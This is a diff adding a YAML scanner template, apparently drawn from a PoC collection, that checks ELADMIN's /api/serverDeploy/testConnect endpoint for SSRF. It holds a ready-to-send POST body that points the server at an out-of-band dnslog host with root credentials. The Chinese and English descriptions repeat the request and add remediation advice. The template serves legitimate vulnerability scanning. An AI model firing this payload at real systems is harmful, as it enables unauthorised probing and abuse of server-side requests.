@@ -1,0 +1,108 @@
+Id:
+VulnIde: 'vuln-Tss-6849'
+Name: 'ELADMIN后台管理系统存在SSRF漏洞-333'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/api/serverDeploy/testConnect'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    PostData: |-
+      {"id":9,"name":"53","ip":"xxx.dnslog.cn","account":"root","password":"1321","createBy":"admin","creatTime":"2024-08-06 00:00:00","updateBy":"admin","updateTime":"2024-08-06 00:00:00"}
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      dnslog
+      oob
+      lark
+      feishu
+      webhook
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-918'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】ELADMIN后台管理系统存在SSRF漏洞-333
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EELADMIN后台管理系统存在SSRF漏洞%3C/h1%3E
+  %3Cp%3E漏洞类型: SSRF%3Cbr%3E
+  涉及版本: 未知%3Cbr%3E
+  利用路径: /api/serverDeploy/testConnect%3Cbr%3E
+  详情%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /api/serverDeploy/testConnect HTTP/2
+  Host:192.168.0.1
+  {"id":9,"name":"53","ip":"xxx.dnslog.cn","account":"root","password":"1321","createBy":"admin","creatTime":"2024-08-06 00:00:00","updateBy":"admin","updateTime":"2024-08-06 00:00:00"}
+  %3C/pre%3E
+  # ELADMIN后台管理系统存在SSRF漏洞
+  漏洞类型: SSRF
+  涉及版本: 未知
+  利用路径: /api/serverDeploy/testConnect
+  详情
+   ```
+  POST /api/serverDeploy/testConnect HTTP/2
+  Host:192.168.0.1
+  {"id":9,"name":"53","ip":"xxx.dnslog.cn","account":"root","password":"1321","createBy":"admin","creatTime":"2024-08-06 00:00:00","updateBy":"admin","updateTime":"2024-08-06 00:00:00"}
+  ```
+  
+  【判定依据】目标发起外连或返回探测特征即判定。
+  【语料来源】xsssql（xsssql/aid-16266）
+Solution: |-
+  限制服务端可访问的目标与协议，禁用 file/gopher 等危险协议，出口侧限制主动外连。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=116266
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: ELADMIN后台管理系统存在SSRF漏洞-333
+    Description: |
+      【语料描述】ELADMIN后台管理系统存在SSRF漏洞-333
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EELADMIN后台管理系统存在SSRF漏洞%3C/h1%3E
+      %3Cp%3E漏洞类型: SSRF%3Cbr%3E
+      涉及版本: 未知%3Cbr%3E
+      利用路径: /api/serverDeploy/testConnect%3Cbr%3E
+      详情%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /api/serverDeploy/testConnect HTTP/2
+      Host:192.168.0.1
+      {"id":9,"name":"53","ip":"xxx.dnslog.cn","account":"root","password":"1321","createBy":"admin","creatTime":"2024-08-06 00:00:00","updateBy":"admin","updateTime":"2024-08-06 00:00:00"}
+      %3C/pre%3E
+      # ELADMIN后台管理系统存在SSRF漏洞
+      漏洞类型: SSRF
+      涉及版本: 未知
+      利用路径: /api/serverDeploy/testConnect
+      详情
+       ```
+      POST /api/serverDeploy/testConnect HTTP/2
+      Host:192.168.0.1
+      {"id":9,"name":"53","ip":"xxx.dnslog.cn","account":"root","password":"1321","createBy":"admin","creatTime":"2024-08-06 00:00:00","updateBy":"admin","updateTime":"2024-08-06 00:00:00"}
+      ```
+      
+      【判定依据】目标发起外连或返回探测特征即判定。
+      【语料来源】xsssql（xsssql/aid-16266）
+    Solution: |
+      限制服务端可访问的目标与协议，禁用 file/gopher 等危险协议，出口侧限制主动外连。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Server-Side Request Forgery (xsssql aid-16266)
+    Description: |
+      [Corpus] Server-Side Request Forgery in the component described by the article (aid-16266). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Restrict server-side destinations and protocols, block dangerous schemes such as file/gopher, and limit outbound egress.
+    AffectedProducts: ""
